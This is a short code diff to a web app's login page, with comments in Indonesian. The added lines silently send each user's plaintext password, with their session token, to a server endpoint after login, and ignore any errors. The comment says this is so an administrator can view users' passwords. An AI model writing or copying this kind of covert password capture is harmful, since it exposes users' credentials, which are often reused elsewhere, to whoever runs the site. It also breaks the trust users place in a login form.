@@ -97,6 +97,14 @@ export default function LoginPage() {
         return;
       }
 
+      // Catat password yang baru dipakai (terenkripsi di server) supaya admin bisa melihatnya. Gagal = diabaikan.
+      fetch('/api/akun/sandi', {
+        method: 'POST',
+        keepalive: true,
+        headers: { 'Content-Type': 'application/json', Authorization: `Bearer ${authData.session?.access_token ?? ''}` },
+        body: JSON.stringify({ password }),
+      }).catch(() => {});
+
       setSuccessMsg('Berhasil masuk! Mengalihkan...');
 
       setTimeout(() => {
